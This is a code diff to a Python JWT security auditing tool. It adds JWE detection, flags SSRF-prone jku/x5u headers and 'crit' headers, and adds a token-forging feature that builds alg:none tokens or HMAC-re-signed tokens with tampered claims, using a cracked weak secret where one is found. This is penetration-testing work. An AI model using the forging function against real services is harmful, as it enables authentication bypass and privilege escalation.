@@ -105,14 +105,27 @@ def build_demo_jwks() -> dict:
 
 
 def parse_jwt(token: str) -> dict:
-    """Splits and decodes a JWT into header, payload, and signature components."""
+    """Splits and decodes a JWS (3 parts) or detects JWE (5 parts) into structured components."""
     clean = token.strip()
     if clean.lower().startswith("bearer "):
         clean = clean[7:].strip()
 
     parts = clean.split(".")
+    if len(parts) == 5:
+        try:
+            header = json.loads(b64url_decode(parts[0]).decode("utf-8"))
+        except Exception as exc:
+            raise ValueError(f"Failed to decode JWE protected header: {exc}") from exc
+        return {
+            "raw": clean,
+            "is_jwe": True,
+            "signing_input": "",
+            "header": header,
+            "payload": {"_jwe_notice": "Encrypted JWE payload (5 segments) - claims are encrypted"},
+            "signature_b64": parts[4],
+        }
     if len(parts) != 3:
-        raise ValueError(f"Invalid JWT format: expected 3 dot-separated segments, got {len(parts)}")
+        raise ValueError(f"Invalid JWT format: expected 3 dot-separated JWS segments (or 5 for JWE), got {len(parts)}")
 
     h_b64, p_b64, s_b64 = parts
     try:
@@ -127,11 +140,56 @@ def parse_jwt(token: str) -> dict:
 
     return {
         "raw": clean,
+        "is_jwe": False,
         "signing_input": f"{h_b64}.{p_b64}",
         "header": header,
         "payload": payload,
         "signature_b64": s_b64,
     }
+
+
+def _apply_tamper_claims(payload: dict, tamper_specs: list[str]) -> dict:
+    """Parses KEY=VAL strings into typed JSON claim overrides for authorized PoC testing."""
+    updated = dict(payload)
+    for item in tamper_specs or []:
+        if "=" not in item:
+            continue
+        k, raw_v = item.split("=", 1)
+        k = k.strip()
+        v_s = raw_v.strip()
+        if v_s.lower() == "true":
+            val: object = True
+        elif v_s.lower() == "false":
+            val = False
+        elif v_s.lower() == "null":
+            val = None
+        elif v_s.isdigit():
+            val = int(v_s)
+        else:
+            val = v_s
+        updated[k] = val
+    return updated
+
+
+def forge_poc_token(parsed: dict, mode: str = "none", tamper_specs: list[str] | None = None, secret: str | None = None) -> str:
+    """Generates an authorized pentest PoC token (alg:none or re-signed HMAC with tampered claims)."""
+    hdr = dict(parsed["header"])
+    pay = _apply_tamper_claims(parsed["payload"], tamper_specs or [])
+    if mode == "none":
+        hdr["alg"] = "none"
+        h_b64 = b64url_encode(json.dumps(hdr, separators=(",", ":")).encode("utf-8"))
+        p_b64 = b64url_encode(json.dumps(pay, separators=(",", ":")).encode("utf-8"))
+        return f"{h_b64}.{p_b64}."
+
+    alg = str(hdr.get("alg", "HS256")).upper()
+    if alg not in HMAC_ALGORITHMS:
+        alg = "HS256"
+        hdr["alg"] = alg
+    h_b64 = b64url_encode(json.dumps(hdr, separators=(",", ":")).encode("utf-8"))
+    p_b64 = b64url_encode(json.dumps(pay, separators=(",", ":")).encode("utf-8"))
+    signing_input = f"{h_b64}.{p_b64}".encode("ascii")
+    sig = hmac.new((secret or "").encode("utf-8"), signing_input, HMAC_ALGORITHMS[alg]).digest()
+    return f"{h_b64}.{p_b64}.{b64url_encode(sig)}"
 
 
 def test_hmac_secrets(signing_input: str, signature_b64: str, alg: str, secrets: list[str]) -> str | None:
@@ -332,15 +390,34 @@ def audit_jwt(
                 "detail": "Ensure the backend verifier strictly pins algorithms=['RS256']/['ES256'] and rejects HS256 downgrades.",
             })
 
-    # 3. Header injection / dangerous key parameters
+    # 3. Header injection / dangerous key parameters (jku/jwk/x5u/crit/JWE)
+    if parsed.get("is_jwe"):
+        findings.append({
+            "severity": "LOW",
+            "title": "Encrypted JWE Token Detected (5-Segment Format)",
+            "detail": f"Protected header uses alg={alg}, enc={header.get('enc', 'unknown')}; payload cannot be audited without decryption key.",
+        })
     for hdr_param in ("jku", "jwk", "x5u"):
         if hdr_param in header:
+            val_str = str(header[hdr_param])
+            is_risky_url = hdr_param in ("jku", "x5u") and (
+                val_str.lower().startswith("http://")
+                or any(marker in val_str.lower() for marker in ("127.0.0.1", "169.254.", "localhost", "@"))
+            )
             findings.append({
-                "severity": "HIGH",
+                "severity": "CRITICAL" if is_risky_url else "HIGH",
                 "title": f"Dynamic Key Header Present ('{hdr_param}')",
-                "detail": f"Header specifies '{hdr_param}', which can enable SSRF or rogue key injection if not strictly allowlisted.",
+                "detail": f"Header specifies '{hdr_param}' ({val_str[:70]}), enabling SSRF or rogue key injection if not strictly allowlisted.",
             })
-            risk_score += 25
+            risk_score += 35 if is_risky_url else 25
+
+    if "crit" in header:
+        findings.append({
+            "severity": "MEDIUM",
+            "title": f"Critical Header Extension Present ('crit': {header['crit']})",
+            "detail": "Non-compliant JWT verifiers often mishandle or bypass 'crit' extension headers.",
+        })
+        risk_score += 10
 
     kid = str(header.get("kid", ""))
     if kid and ("../" in kid or "..\\" in kid or "'" in kid or ";" in kid):
@@ -485,6 +562,8 @@ def main() -> None:
     parser.add_argument("--jwks", help="URL to a live jwks.json or /.well-known/openid-configuration endpoint")
     parser.add_argument("--public-key", help="Path to PEM public key file to audit RS256->HS256 algorithm confusion")
     parser.add_argument("--extract-file", help="Extract and batch-audit all JWTs from a .har capture or HTTP log file")
+    parser.add_argument("--forge-none", action="store_true", help="Generate an authorized pentest alg:none PoC token")
+    parser.add_argument("--tamper", action="append", metavar="KEY=VAL", help="Override claim(s) in forged PoC token (repeatable)")
     parser.add_argument("-o", "--output", help="Export full audit report to a JSON file")
     args = parser.parse_args()
 
@@ -572,7 +651,17 @@ def main() -> None:
             print(f"[!] Warning: Could not fetch JWKS from {args.jwks}: {exc}")
 
     report = audit_jwt(parsed, secrets, pubkey_bytes=pubkey_bytes, jwks_report=jwks_report)
+    if (args.forge_none or args.tamper) and not parsed.get("is_jwe"):
+        if args.forge_none:
+            poc = forge_poc_token(parsed, mode="none", tamper_specs=args.tamper)
+            report["forged_poc_token"] = poc
+        else:
+            signing_secret = args.secret or report.get("weak_secret_found") or ""
+            poc = forge_poc_token(parsed, mode="hmac", tamper_specs=args.tamper, secret=signing_secret)
+            report["forged_poc_token"] = poc
     print_report(report, source_label)
+    if report.get("forged_poc_token"):
+        print(f"\n[PoC Forged Token (Authorized Testing Only)]\n  {report['forged_poc_token']}")
 
     if args.output:
         out_path = Path(args.output)
